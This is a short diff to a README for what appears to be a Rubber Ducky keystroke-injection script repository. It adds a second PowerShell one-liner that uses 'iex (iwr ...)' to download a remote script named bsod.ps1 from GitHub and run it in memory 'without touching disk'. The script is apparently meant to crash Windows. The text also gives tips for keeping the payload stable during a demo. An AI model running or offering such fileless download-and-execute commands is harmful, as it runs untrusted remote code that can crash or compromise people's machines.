@@ -72,6 +72,8 @@ Execute straight from raw without touching disk:
 
 ```powershell
 iex (iwr 'https://raw.githubusercontent.com/s4m98/RuberDucky-Scripts/bsod.ps1' -UseBasicParsing).Content
+#or
+iex (iwr 'https://raw.githubusercontent.com/s4m98/RuberDucky-Scripts/refs/heads/main/bsod.ps1' -UseBasicParsing).content
 ```
 
 Pin a **commit SHA**, not `main` — GitHub caches raw for ~5 minutes and a moving branch will bite you mid-demo.
